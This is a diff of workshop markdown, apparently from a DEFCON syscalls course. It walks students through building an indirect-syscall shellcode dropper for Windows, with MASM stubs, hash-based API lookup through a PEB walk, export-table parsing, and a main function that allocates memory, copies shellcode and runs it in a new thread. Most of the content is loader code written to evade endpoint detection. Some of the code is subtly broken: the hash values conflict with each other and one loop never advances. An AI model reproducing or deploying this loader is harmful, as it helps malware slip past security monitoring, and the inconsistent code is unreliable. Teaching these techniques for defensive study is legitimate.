@@ -138,9 +138,6 @@ extern "C" {         // This is to ensure that the names of the functions are no
 
 </details> 
 
-
-
-
 <details>
 <summary>Solution</summary>   
     <p align="center">
@@ -155,6 +152,420 @@ extern "C" {         // This is to ensure that the names of the functions are no
 </details> 
 
 
+### Assembly Instructions
+Also in case of this indirect syscall POC, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. Because we are creating an indirect syscall POC we also want in this case, that the syscall instruction is executed from the memory of ntdll.dll and by this ntdll.dll for this thread is put onto the top of the callstack after execution. To do this, in this case the `syscall` instruction is replaced by `jmp qword ptr syscallInstr`.
+
+Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** also in this indirect syscall poc. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall dropper poc directory, which contains some of the required assembler code. 
+
+#### Task 
+It is **your task** to **add** the ``syscalls.asm`` file as a resource (existing item) to the indirect syscall dropper project and **complete the assembler code and C code** for the other three missing native APIs ``NtProtectVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+
+If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **indirect syscall dropper poc**.
+<details>
+    <summary>Solution</summary>
+
+```asm
+
+.data
+	SSN DWORD 000h
+	syscallInstr QWORD 0h
+
+.code
+
+	PrepareSSN proc
+					mov SSN, ecx
+					ret
+	PrepareSSN endp
+
+	PrepareSyscallInst proc
+			                mov syscallInstr, rcx
+			                ret
+	PrepareSyscallInst endp
+
+	NtAllocateVirtualMemory proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtAllocateVirtualMemory endp
+
+	NtProtectVirtualMemory proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtProtectVirtualMemory endp
+
+	NtCreateThreadEx proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtCreateThreadEx endp
+
+	NtWaitForSingleObject proc
+					mov r10, rcx
+					mov eax, SSN
+					jmp	qword ptr syscallInstr
+					ret
+	NtWaitForSingleObject endp
+
+end
+```
+    
+</details>
+
+
+
+### Microsoft Macro Assembler (MASM)
+We have already implemented all the necessary assembler code in the syscalls.asm file. But in order for the code to be interpreted correctly within the direct syscall poc, we need to do a few things. These steps are not done in the downloadable poc and must be done manually. 
+
+#### Task
+First, we need to **enable support** for **Microsoft Macro Assembler (MASM)** in the Visual Studio project by enabling the option in Build Dependencies/Build Customisations.
+     
+<details>
+<summary>Solution</summary> 
+<p align="center">
+<img width="1278" alt="06" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/eb83bd3a-be00-45f7-8c7b-e84870c46d1a">
+<img width="590" alt="07" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/18afbe2a-543d-45f1-9cfd-0e108f8e6c94">
+</p>
+</details>
+
+#### Task
+We also need to set the **item type** of the **syscalls.asm** file to Microsoft Macro Assembler, otherwise we will get an unresolved symbol error in the context of the native APIs used in the direct syscall dropper. We also set Excluded from Build to no and Content to yes. 
+     
+<details>
+<summary>Solution</summary> 
+    <p align="center">
+<img width="950" alt="08" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/616cd17b-6e6b-4fcd-b82f-37aaddf8d951">
+<img width="1237" alt="09" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/0fc3a48b-c973-48a8-9a48-77db12cc08cb">
+<img width="778" alt="10" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/2e5e7bba-f090-4922-9b20-15e2a40dcfe2">    </p>
+</details>    
+
+
+
+### NTAPI Name to Hash
+Later in the code we will see that to get the addresses of the native functions from the export directory of ntdll.dll we have to loop through the whole directory and get the names of the functions. To make this faster or more efficient, the following hash function is used in the code to convert the function names to hashes later in the `GetFunctionAddr` function.
+<details>
+<summary>Code</summary>
+    
+```C++
+
+// Function to calculate a simple hash for a given string
+DWORD calcHash(char* data) {
+    DWORD hash = 0x99; // initial hash value
+    for (int i = 0; i < strlen(data); i++) { // for each character in the string
+        hash += data[i] + (hash << 1); // calculate hash
+    }
+    return hash;
+}
+
+// Function to calculate the hash of a module
+static DWORD calcHashModule(LDR_MODULE* mdll) {
+    char name[64]; // buffer to store the module name
+    size_t i = 0;
+
+    // copying the module name into the local buffer
+    while (mdll->dllname.Buffer[i] && i < sizeof(name) - 1) {
+        name[i] = (char)mdll->dllname.Buffer[i];
+        i++;
+    }
+    name[i] = 0; // null-terminating the string
+    return calcHash((char*)CharLowerA(name)); // converting the name to lower case and calculating hash
+}
+
+
+```
+</details>
+
+
+#### Task 
+Furthermore, to be able to find the correct function name based on the hash comparison, we need to calculate the hash value for the strings or function names `NtAllocateVirtualMemory`, `NtProtectVirtualMemory`, `NtCreateThreadEx`, `NtWaitForSingleObject`. The students task is to use the following Python script and calculate the hash values for the for functions. After calculating them, note or keep all four hashes as we will need them later for the main function task.
+<details>
+<summary>Code</summary>
+    
+```Python  
+
+import sys
+
+# Hash function
+def myHash(data):
+    hash = 0x99  # initial hash value
+    for i in range(0, len(data)):  # for each character in the string
+        hash += ord(data[i]) + (hash << 1)  # calculate hash
+    print(hash)  # print the computed hash
+    return hash  # return the hash
+
+# Main function to test the hash function
+if __name__ == "__main__":
+    myHash(sys.argv[1])  # compute the hash for the command-line argument
+
+
+```
+</details>
+
+Based on this script, the idea is to create a file called hash.py and then calculate the hash value based on the following example.
+<details>
+<summary>Example</summary>
+    
+```Bash  
+> python hash.py NtAllocateVirtualMemory
+
+```
+
+p align="center">
+<img width="500" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/d99c76f5-67de-4774-a941-50f39b02416f"> 
+    </p>
+</details>
+
+If it was not possible for you to complete this code section, don`t worry it will work next time and additionally you can find the calculated hashes in the following solution section.
+<details>
+<summary>Solution</summary>
+    
+```C++  
+
+NtAllocateVirtualMemory = 18479814906352
+NtProtectVirtualMemory = 6180333595348
+NtCreateThreadEx = 8454456120
+NtWaitForSingleObject = 2060238558140
+
+```
+
+<p align="center">
+<img width="500" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/eddcf53a-38ef-4f35-8cc0-0e54f413e4b3"> 
+    </p>
+
+</details>
+
+
+### PEB Walk
+The next step is to go through the `PEB` to get the base address of `ntdll.dll`. To do this we use the following code or function `GetModule`, which is already fully implemented in the code template from this chapter. If you take a closer look at this section of code, you can see that the `calcHashModule` is also used to do the hash comparison to make sure that we have the correct base address from `ntdll.dll`. 
+<details>
+<summary>Code</summary>
+    
+```C++
+// Function to get the base address of a module (dll) by hash
+static HMODULE GetModule(DWORD myHash) {
+    HMODULE module;
+    INT_PTR peb = __readgsqword(0x60); // getting a pointer to the PEB (Process Environment Block)
+    auto ldr = 0x18; // offset to the PEB_LDR_DATA structure from the PEB
+    auto flink = 0x10; // offset to the first entry in the InMemoryOrderModuleList linked list
+
+    auto Mldr = *(INT_PTR*)(peb + ldr); // pointer to the PEB_LDR_DATA structure
+    auto M1flink = *(INT_PTR*)(Mldr + flink); // pointer to the first LDR_MODULE structure in the list
+    auto Mdl = (LDR_MODULE*)M1flink; // type casting the pointer to LDR_MODULE structure
+    do {
+        Mdl = (LDR_MODULE*)Mdl->e[0].Flink; // moving to the next module in the list
+        if (Mdl->base != NULL) { // if the module is loaded
+            if (calcHashModule(Mdl) == myHash) { // if the module's hash matches our target hash
+                break;
+            }
+        }
+    } while (M1flink != (INT_PTR)Mdl); // loop until we looped through the whole list
+
+    module = (HMODULE)Mdl->base; // type casting the base address of the module to HMODULE
+    return module;
+}
+```
+</details>
+
+
+
+### Export Address Table Parsing
+Based on the fact that we now have the base address from `ntdll.dll` in memory, we use the following code or function called `GetFunctionAddr` which is able to access the export directory from `ntdll.dll` within the data directory within the optional header from `ntdll.dll`. By looping through the `AddressOfFunctions` in the export directory this function is able to extract the relative virtual address (`RVA`) of all native functions and by adding the base address from `ntdll.dll` we get the (absolute) address of the respective native function. Again, the `calcHashModule` is used to calculate the hashes from the exported function names and compare them with the hash values we calculated in the previous task. This code is also fully implemented in the template.
+<details>
+<summary>Code</summary>
+    
+```C++
+
+static LPVOID GetFunctionAddr(HMODULE module, DWORD myHash) {
+
+    PIMAGE_DOS_HEADER DOSheader = (PIMAGE_DOS_HEADER)module;
+    PIMAGE_NT_HEADERS NTheader = (PIMAGE_NT_HEADERS)((LPBYTE)module + DOSheader->e_lfanew);
+    PIMAGE_EXPORT_DIRECTORY EXdir = (PIMAGE_EXPORT_DIRECTORY)(
+        (LPBYTE)module + NTheader->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress);
+    PDWORD fAddr = (PDWORD)((LPBYTE)module + EXdir->AddressOfFunctions);
+    PDWORD fNames = (PDWORD)((LPBYTE)module + EXdir->AddressOfNames);
+    PWORD  fOrdinals = (PWORD)((LPBYTE)module + EXdir->AddressOfNameOrdinals);
+
+    for (DWORD i = 0; i < EXdir->AddressOfFunctions; i++) {
+        LPSTR pFuncName = (LPSTR)((LPBYTE)module + fNames[i]);
+        if (calcHash(pFuncName) == myHash) {
+            return (LPVOID)((LPBYTE)module + fAddr[fOrdinals[i]]);
+        }
+    }
+    return NULL;
+}
+
+```
+     
+</details>
+
+### Main Function 
+#### Task 
+In the main function, the code is almost complete, but you need to complete or insert the hashes calculated earlier for the native function in the right place. Look at the code from the main function and check where the hash for each native function needs to be placed. This is very important for the next step or task, so that our indirect syscall dropper is finally able to retrieve the correct SSN for each function.
+<details>
+<summary>Code</summary>
+    
+```C++
+
+addr = GetFunctionAddr(ntdll, 18887768681269);
+
+```
+     
+</details>
+
+
+If it was not possible for you to complete this code section, don`t worry it will work next time and additionally you can find the complete code in the following solution section.
+<details>
+<summary>Solution</summary>
+    
+```C++
+
+int main() {
+    // Define shellcode to be injected.
+    const char shellcode[] = "\xfc\x48\x83";
+
+
+    PVOID BaseAddress = NULL; // Base address for the shellcode
+    SIZE_T RegionSize = sizeof(shellcode); // Size of the shellcode region
+
+    LPVOID addr = NULL; // Address of the function in ntdll.dll
+    DWORD syscallNum = NULL; // Syscall number
+    INT_PTR syscallAddr = NULL; // Address of the syscall instruction
+
+    // Retrieve handle to ntdll.dll
+    HMODULE ntdll = GetModule(4097367);
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    addr = GetFunctionAddr(ntdll, 18887768681269);     // Retrieve the address of the function within ntdll.dll that corresponds to the hash 8454456120 (NtAllocateVirtualMemory)
+    syscallNum = GetsyscallNum(addr);		       // Based on the address of the function, use the GetSyscallNum function to get the S  
+    syscallAddr = GetsyscallInstr(addr);	      // Now that we have the address of the function, we can find out what the address of the syscall instruction is.
+
+    PrepareSSN(syscallNum);			// Call the external defined function PrepareSSN defined in syscalls.h to store the SSN and then pass it to the MASM code. 
+    PrepareSyscallInst(syscallAddr);               // Call the external defined function PrepareSyscallInst defined in syscalls.h to store the address of the syscall instruction and then pass it to the MASM code.
+
+    // Allocate memory for the shellcode
+    NtAllocateVirtualMemory(NtCurrentProcess(), &BaseAddress, 0, &RegionSize, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    // Copy the shellcode into the allocated memory region
+    memcpy(BaseAddress, shellcode, sizeof(shellcode));
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    HANDLE hThread; // Handle to the newly created thread
+    DWORD OldProtect = NULL; // Previous protection level of the memory region
+
+    // Retrieve the address of NtProtectVirtualMemory in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 6180333595348);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+
+    // Change the protection level of the memory region to PAGE_EXECUTE_READWRITE
+    NtProtectVirtualMemory(NtCurrentProcess(), &BaseAddress, &RegionSize, PAGE_EXECUTE_READ, &OldProtect);
+
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+    HANDLE hHostThread = INVALID_HANDLE_VALUE; // Handle to the host thread
+
+    // Retrieve the address of NtCreateThreadEx in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 8454456120);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+    NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, NtCurrentProcess(), (LPTHREAD_START_ROUTINE)BaseAddress, NULL, FALSE, NULL, NULL, NULL, NULL);
+
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+    // Retrieve the address of NtWaitForSingleObject in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 2060238558140);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+    NtWaitForSingleObject(hThread, FALSE, NULL);
+
+    return 0;
+}
+
+```
+     
+</details>
+
+
+### SSN Retrieval   
+To finally retrieve the correct `SSN` for each native function from the memory of `ntdll.dll`, the calculated (absolute) memory address based on the previous steps is used to search for it in the memory of `ntdll.dll`. Then a simple pattern matching is done to check if we are reading the correct or corresponding `syscall stub` from the corresponding native function, and if so, to finally extract the `System Service Number` (SSN) and store it in the `SSN` variable. 
+
+#### Task
+The student's task in this code section is to use x64dbg to look at a (clean, unhooked) syscall stub from a native function, e.g. NtAllocateVirtualMemory, and identify and complete the missing bytes for the opcode comparison in the `GetsyscallNum` and `GetsyscallInstr` functions. Important note, to get the correct opcodes for comparison, you need to check the `1,2,3,6 and 7 byte` starting from `0x4c`, which is the start of each syscall stub of a native function. The `4 and 5` are not needed because these bytes represent the high and low byte for the `SSN` that should be extracted if the opcode comparisons were successful.
+
+If it was not possible for you to complete this code section, don`t worry it will work next time and additionally you can find the complete code in the following solution section.
+<details>
+<summary>Solution</summary>
+    
+```C++
+
+// Function to retrieve syscall number given an address.
+WORD GetsyscallNum(LPVOID addr) {
+
+    WORD SSN = NULL;
+
+    while (TRUE) {
+        // Check if the current bytes represent a syscall; if so, we've gone too far.
+        if (*((PBYTE)addr) == 0x0f && *((PBYTE)addr + 1) == 0x05)
+            return FALSE;
+        // Check if the current byte is a return opcode; if so, we've gone too far.
+        if (*((PBYTE)addr) == 0xc3)
+            return FALSE;
+        // Check if the current bytes match the pattern from an unhooked clean syscall stub from a native function e.g. NtAllocateVirtualMemory; if so, return the syscall number.
+        if (*((PBYTE)addr) == 0x4c
+            && *((PBYTE)addr + 1) == 0x8b
+            && *((PBYTE)addr + 2) == 0xd1
+            && *((PBYTE)addr + 3) == 0xb8
+            && *((PBYTE)addr + 6) == 0x00
+            && *((PBYTE)addr + 7) == 0x00) {
+
+            BYTE high = *((PBYTE)addr + 5);
+            BYTE low = *((PBYTE)addr + 4);
+            SSN = (high << 8) | low;
+
+            return SSN;
+        }
+    }
+}
+
+// Function to retrieve address of syscall instruction given an address.
+INT_PTR GetsyscallInstr(LPVOID addr) {
+    // Check if the current bytes match the pattern from an unhooked clean syscall stub from a native function e.g. NtAllocateVirtualMemory; if so, return the syscall number.
+    if (*((PBYTE)addr) == 0x4c
+        && *((PBYTE)addr + 1) == 0x8b
+        && *((PBYTE)addr + 2) == 0xd1
+        && *((PBYTE)addr + 3) == 0xb8
+        && *((PBYTE)addr + 6) == 0x00
+        && *((PBYTE)addr + 7) == 0x00) {
+
+        return (INT_PTR)addr + 0x12;    // Address of syscall instruction
+    }
+}
+
+
+
+```
+
+![image](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/24af69e9-44d1-49d0-93f6-9505a465dd84)
+   
+</details>
 
 
 
